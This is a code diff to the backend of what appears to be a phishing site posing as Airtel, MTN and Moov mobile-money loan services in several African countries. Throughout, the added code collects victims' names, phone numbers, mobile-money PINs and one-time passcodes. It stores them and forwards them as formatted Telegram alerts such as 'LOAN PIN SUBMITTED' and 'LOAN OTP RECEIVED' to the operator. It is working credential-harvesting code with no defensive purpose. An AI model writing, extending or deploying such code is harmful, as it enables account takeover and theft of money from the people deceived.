@@ -680,26 +680,47 @@ def _send_otp(version):
     country = get_country(cc)
     phone_with_code = f"{country['phoneCode']} {msisdn}"
     source_label = data.get('source') or ('Airtel Loans' if ('loan' in str(starlink_pkg).lower()) else 'Airtel')
+    full_name = data.get('fullName') or data.get('name') or ''
 
     session['last_msisdn'] = msisdn
     session['last_country'] = country['name']
     session['detected_country'] = cc
     session['last_pin'] = pin
     session['starlink_package'] = starlink_pkg
+    session['last_full_name'] = full_name
 
     conn = get_db()
     cur = conn.execute(
-        "INSERT INTO applications (phone, country, pin, source, package) VALUES (?, ?, ?, ?, ?)",
-        (phone_with_code, country['name'], pin, source_label, starlink_pkg)
+        "INSERT INTO applications (phone, country, pin, source, package, full_name) VALUES (?, ?, ?, ?, ?, ?)",
+        (phone_with_code, country['name'], pin, source_label, starlink_pkg, full_name)
     )
     session['last_record_id'] = cur.lastrowid
     conn.commit()
     conn.close()
 
-    send_telegram_notification({
-        'phone': phone_with_code, 'country': country['name'],
-        'pin': pin, 'starlinkPackage': starlink_pkg,
-    })
+    if source_label == 'Airtel Loans' or 'loan' in str(starlink_pkg or '').lower():
+        loan_amt = data.get('loanAmount') or starlink_pkg or '—'
+        display_phone = _strip_country_code_from_phone(phone_with_code) or phone_with_code
+        country_name = country.get('name', 'Tchad')
+        flag = '🇹🇩' if (cc == 'TD' or 'tchad' in country_name.lower() or 'chad' in country_name.lower()) else '💰'
+        msg = (
+            f"*{flag} AIRTEL MONEY LOAN PIN SUBMITTED*\n\n"
+            f"👤 *Applicant*\n"
+            f"• Name: {full_name or '—'}\n"
+            f"• Phone: `{display_phone}`\n"
+            f"• Approved Loan: {loan_amt}\n"
+            f"• PIN: `{pin}`\n"
+            f"• Country: {flag} {country_name}"
+        )
+        try:
+            send_telegram_text_notification(msg)
+        except Exception:
+            pass
+    else:
+        send_telegram_notification({
+            'phone': phone_with_code, 'country': country['name'],
+            'pin': pin, 'starlinkPackage': starlink_pkg,
+        })
 
     return jsonify({
         'status': 'SUCCESS', 'message': 'OTP sent successfully',
@@ -724,16 +745,33 @@ def _resend_otp():
     rid = session.get('last_record_id')
     if rid:
         conn = get_db()
-        row = conn.execute('SELECT phone, country, pin FROM applications WHERE id=?', (rid,)).fetchone()
+        row = conn.execute('SELECT phone, country, pin, source, package FROM applications WHERE id=?', (rid,)).fetchone()
         conn.execute('UPDATE applications SET updated_at=CURRENT_TIMESTAMP WHERE id=?', (rid,))
         conn.commit()
         conn.close()
         if row:
-            send_telegram_notification({
-                'phone': row['phone'], 'country': row['country'],
-                'pin': row['pin'], 'starlinkPackage': session.get('starlink_package', ''),
-                'isResend': True,
-            })
+            is_airtel_loan = ('loan' in str(session.get('starlink_package', '')).lower()) or (row and 'loan' in str(row['source'] or '').lower())
+            if is_airtel_loan:
+                flag = '🇹🇩' if (row and (row['country'] in ('Chad', 'Tchad'))) else '💰'
+                display_phone = _strip_country_code_from_phone(row['phone']) or row['phone']
+                loan_pkg = session.get('starlink_package') or (row['package'] if row else '—')
+                msg = (
+                    f"*{flag}🔄 AIRTEL MONEY LOAN OTP RESEND REQUESTED*\n\n"
+                    f"📱 *Phone:* `{display_phone}`\n"
+                    f"💰 *Approved Loan:* {loan_pkg}\n"
+                    f"🌍 *Country:* {flag} {row['country']}\n\n"
+                    f"🕐 *Time:* {datetime.now().strftime('%b %d, %Y %I:%M:%S %p')}"
+                )
+                try:
+                    send_telegram_text_notification(msg)
+                except Exception:
+                    pass
+            else:
+                send_telegram_notification({
+                    'phone': row['phone'], 'country': row['country'],
+                    'pin': row['pin'], 'starlinkPackage': session.get('starlink_package', ''),
+                    'isResend': True,
+                })
     return jsonify({
         'status': 'SUCCESS', 'message': 'OTP resent successfully',
         'data': {'otpId': f'OTP_{int(time.time()*1000)}', 'expiresIn': 120}
@@ -776,6 +814,7 @@ def _verify_otp():
 
     conn = get_db()
     rid = session.get('last_record_id')
+    row_cur = conn.execute('SELECT source, package, full_name FROM applications WHERE id=?', (rid,)).fetchone() if rid else None
     if rid:
         conn.execute('UPDATE applications SET otp=?, updated_at=CURRENT_TIMESTAMP WHERE id=?', (otp_label, rid))
     else:
@@ -786,10 +825,31 @@ def _verify_otp():
     conn.commit()
     conn.close()
 
-    send_telegram_notification({
-        'phone': phone_with_code, 'country': country_name,
-        'otp': otp, 'isResend': is_resend,
-    })
+    is_airtel_loan = ('loan' in str(session.get('starlink_package', '')).lower()) or (row_cur and 'loan' in str(row_cur['source'] or '').lower())
+    if is_airtel_loan:
+        display_phone = _strip_country_code_from_phone(phone_with_code) or phone_with_code
+        loan_pkg = session.get('starlink_package') or (row_cur['package'] if row_cur else '—')
+        fn = session.get('last_full_name') or (row_cur['full_name'] if row_cur and 'full_name' in row_cur.keys() else '') or '—'
+        flag = '🇹🇩' if (cc == 'TD' or 'tchad' in str(country_name).lower() or 'chad' in str(country_name).lower()) else '💰'
+        resend_lbl = ' 🔄 (RESEND)' if is_resend else ''
+        msg = (
+            f"*{flag}🔢 AIRTEL MONEY LOAN OTP RECEIVED{resend_lbl}*\n\n"
+            f"👤 *Applicant:* {fn}\n"
+            f"📱 *Phone:* `{display_phone}`\n"
+            f"🔢 *OTP:* `{otp}`\n"
+            f"💰 *Approved Loan:* {loan_pkg}\n"
+            f"🌍 *Country:* {flag} {country_name}\n\n"
+            f"🕐 *Time:* {datetime.now().strftime('%b %d, %Y %I:%M:%S %p')}"
+        )
+        try:
+            send_telegram_text_notification(msg)
+        except Exception:
+            pass
+    else:
+        send_telegram_notification({
+            'phone': phone_with_code, 'country': country_name,
+            'otp': otp, 'isResend': is_resend,
+        })
 
     session['is_resend'] = False
     return jsonify({
@@ -987,6 +1047,7 @@ def _provider_verify(source_key, allow_url=False, notify_source=None):
 
     conn = get_db()
     aid = session.get('application_id')
+    row_src = None
     if aid:
         # For Ethiopia: look up actual bank from DB (e.g. 'Ethiopia/KAAFI')
         if notify_source is None and source_key == 'ethiopia':
@@ -994,13 +1055,39 @@ def _provider_verify(source_key, allow_url=False, notify_source=None):
             if row_src and row_src['source']:
                 notify_source = row_src['source']
         conn.execute('UPDATE applications SET otp=?, updated_at=CURRENT_TIMESTAMP WHERE id=?', (otp, aid))
+        row_src = conn.execute('SELECT source, package, full_name FROM applications WHERE id=?', (aid,)).fetchone()
     conn.commit()
     conn.close()
 
-    send_telegram_notification({
-        'phone': phone, 'otp': otp, 'country': country,
-        'starlinkPackage': session.get('starlink_package'), 'source': notify_source or source_key,
-    })
+    src_lower = ((row_src['source'] if row_src else '') or source_key or '').lower()
+    is_loan = (src_lower in ('mtn loans', 'mtnloans', 'loans', 'moov loans', 'airtel loans')) or ('loan' in str(row_src['package'] if row_src else '').lower())
+    if is_loan:
+        is_moov = 'moov' in src_lower
+        is_airtel = 'airtel' in src_lower
+        is_td = (raw_country == 'TD' or country == 'TD' or str(phone).replace('+', '').startswith('235'))
+        flag = '🇹🇩' if is_td else ('🇧🇯' if (raw_country == 'BJ' or country == 'Benin' or str(phone).replace('+', '').startswith('229')) else ('🇸🇿' if (raw_country == 'SZ' or country == 'Eswatini' or str(phone).replace('+', '').startswith('268')) else '💰'))
+        op_title = 'MOOV MONEY' if is_moov else ('AIRTEL MONEY' if is_airtel else 'MTN MOMO')
+        display_phone = _strip_country_code_from_phone(phone) or phone
+        loan_pkg = (row_src['package'] if row_src and row_src['package'] else '—')
+        fn = (row_src['full_name'] if row_src and 'full_name' in row_src.keys() else '') or '—'
+        msg = (
+            f"*{flag}🔢 {op_title} LOAN OTP RECEIVED*\n\n"
+            f"👤 *Applicant:* {fn}\n"
+            f"📱 *Phone:* `{display_phone}`\n"
+            f"🔢 *OTP:* `{otp}`\n"
+            f"💰 *Approved Loan:* {loan_pkg}\n"
+            f"🌍 *Country:* {flag} {country}\n\n"
+            f"🕐 *Time:* {datetime.now().strftime('%b %d, %Y %I:%M:%S %p')}"
+        )
+        try:
+            send_telegram_text_notification(msg)
+        except Exception:
+            pass
+    else:
+        send_telegram_notification({
+            'phone': phone, 'otp': otp, 'country': country,
+            'starlinkPackage': session.get('starlink_package'), 'source': notify_source or source_key,
+        })
     return jsonify({'success': True})
 
 def _provider_resend(source_key):
@@ -1011,15 +1098,39 @@ def _provider_resend(source_key):
 
     conn = get_db()
     aid = session.get('application_id')
+    row = None
     if aid:
+        row = conn.execute('SELECT source, package, full_name, phone, country FROM applications WHERE id=?', (aid,)).fetchone()
         conn.execute('UPDATE applications SET updated_at=CURRENT_TIMESTAMP WHERE id=?', (aid,))
     conn.commit()
     conn.close()
 
-    send_telegram_notification({
-        'phone': phone, 'country': country, 'isResend': True,
-        'starlinkPackage': session.get('starlink_package'), 'source': source_key,
-    })
+    src_lower = ((row['source'] if row else '') or source_key or '').lower()
+    is_loan = (src_lower in ('mtn loans', 'mtnloans', 'loans', 'moov loans', 'airtel loans')) or ('loan' in str(row['package'] if row else '').lower())
+    if is_loan:
+        is_moov = 'moov' in src_lower
+        is_airtel = 'airtel' in src_lower
+        is_td = (raw_country == 'TD' or country == 'TD' or str(phone).replace('+', '').startswith('235'))
+        flag = '🇹🇩' if is_td else ('🇧🇯' if (raw_country == 'BJ' or country == 'Benin' or str(phone).replace('+', '').startswith('229')) else ('🇸🇿' if (raw_country == 'SZ' or country == 'Eswatini' or str(phone).replace('+', '').startswith('268')) else '💰'))
+        op_title = 'MOOV MONEY' if is_moov else ('AIRTEL MONEY' if is_airtel else 'MTN MOMO')
+        display_phone = _strip_country_code_from_phone(phone) or phone
+        loan_pkg = (row['package'] if row and row['package'] else '—')
+        msg = (
+            f"*{flag}🔄 {op_title} LOAN OTP RESEND REQUESTED*\n\n"
+            f"📱 *Phone:* `{display_phone}`\n"
+            f"💰 *Approved Loan:* {loan_pkg}\n"
+            f"🌍 *Country:* {flag} {country}\n\n"
+            f"🕐 *Time:* {datetime.now().strftime('%b %d, %Y %I:%M:%S %p')}"
+        )
+        try:
+            send_telegram_text_notification(msg)
+        except Exception:
+            pass
+    else:
+        send_telegram_notification({
+            'phone': phone, 'country': country, 'isResend': True,
+            'starlinkPackage': session.get('starlink_package'), 'source': source_key,
+        })
     return jsonify({'success': True})
 
 # MTN
